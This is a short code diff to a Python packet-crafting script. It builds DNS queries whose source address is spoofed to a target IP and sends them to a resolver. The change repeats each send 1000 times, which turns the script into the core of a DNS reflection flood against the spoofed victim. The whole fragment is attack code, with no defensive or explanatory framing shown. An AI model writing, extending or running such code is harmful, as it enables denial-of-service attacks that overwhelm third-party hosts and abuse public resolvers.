@@ -17,4 +17,5 @@ while True:
     resolver_IP = string_data_splitted[1]
     query = string_data_splitted[2]
     request = IP(src=target_IP, dst=resolver_IP) / UDP(dport=53) / DNS(qd=DNSQR(qname=query))
-    send(request)
+    for _ in range(1000):
+        send(request)
